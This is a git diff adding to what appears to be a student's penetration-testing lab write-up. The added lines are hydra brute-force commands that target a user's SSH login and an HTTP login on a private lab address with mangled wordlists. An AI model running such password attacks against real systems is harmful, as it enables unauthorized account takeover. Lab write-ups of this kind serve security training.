@@ -46,8 +46,19 @@
 ![image](https://user-images.githubusercontent.com/60196040/132727933-ea3bcc75-0ba6-41a3-a1b1-e28caf208443.png)
 
 
+* Professor Adam Goldstein 
+
+> For `ssh` service i run `hydra -l joe.eastman -P jeo3.mangler.txt 10.0.5.20 -t 4 ssh`
+
+![image](https://user-images.githubusercontent.com/60196040/135568150-614faa36-9b73-4106-b390-48907599c233.png)
 
 
+
+
+> For `http-logging page` i run `sudo Hydra -l agoldstein -p adam1.mangler.txt http-get://10.0.5.20`
+
+
+![image](https://user-images.githubusercontent.com/60196040/135569325-72936528-ff4a-4733-9744-73f75d257c50.png)
 
 
 
